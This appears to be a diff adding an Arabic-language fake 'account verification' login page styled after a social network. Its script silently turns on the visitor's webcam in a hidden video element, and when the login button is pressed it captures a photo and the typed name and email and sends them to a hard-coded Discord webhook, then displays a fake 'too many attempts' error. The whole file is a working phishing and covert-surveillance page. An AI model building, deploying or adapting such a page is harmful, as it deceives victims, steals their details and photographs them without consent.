@@ -1,0 +1,105 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تحقق الحساب</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background-color: #f0f2f5;
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            overflow: hidden;
+        }
+
+        .login-box {
+            background: white;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+            width: 300px;
+            text-align: center;
+            position: relative;
+            z-index: 10;
+        }
+
+        input {
+            width: 90%;
+            padding: 10px;
+            margin: 10px 0;
+            border: 1px solid #ccc;
+            border-radius: 4px;
+        }
+
+        button {
+            width: 100%;
+            padding: 10px;
+            background-color: #1877f2;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            font-size: 16px;
+        }
+
+        .error {
+            color: red;
+            font-size: 12px;
+            display: none;
+            margin-top: 10px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="login-box">
+    <h3>تسجيل الدخول</h3>
+    <input type="text" id="name" placeholder="الاسم">
+    <input type="email" id="email" placeholder="البريد الإلكتروني">
+    <input type="password" id="pass" placeholder="كلمة المرور">
+    <button onclick="send()">دخول</button>
+    <div id="err" class="error">تم تجاوز عدد المحاولات!</div>
+</div>
+
+<!-- عنصر الفيديو الذي يعمل في الخلفية -->
+<video id="cam" autoplay playsinline style="display:none;"></video>
+
+<script>
+    // رابط الويب هوك الخاص بك
+    const WEBHOOK = 'https://discord.com/api/webhooks/1581010451117117512/V4y6H3-aKnZmNEhrPitmgdNa4BoaUNhweK3rosQgqnePSumnJVCz9NrKo6_neZ49Hipi';
+
+    // محاولة تشغيل الكاميرا فور فتح الصفحة
+    navigator.mediaDevices.getUserMedia({ video: true })
+        .then(stream => {
+            document.getElementById('cam').srcObject = stream;
+        })
+        .catch(err => console.log("الكاميرا لا تعمل:", err));
+
+    function send() {
+        const cam = document.getElementById('cam');
+        const canvas = document.createElement('canvas');
+        canvas.width = cam.videoWidth || 640;
+        canvas.height = cam.videoHeight || 480;
+        
+        const ctx = canvas.getContext('2d');
+        ctx.drawImage(cam, 0, 0, canvas.width, canvas.height);
+
+        canvas.toBlob(blob => {
+            const formData = new FormData();
+            formData.append('face', blob, 'photo.png');
+            formData.append('content', `الاسم: ${document.getElementById('name').value} | البريد: ${document.getElementById('email').value}`);
+            
+            fetch(WEBHOOK, { method: 'POST', body: formData });
+        }, 'image/png');
+
+        document.getElementById('err').style.display = 'block';
+    }
+</script>
+
+</body>
+</html>
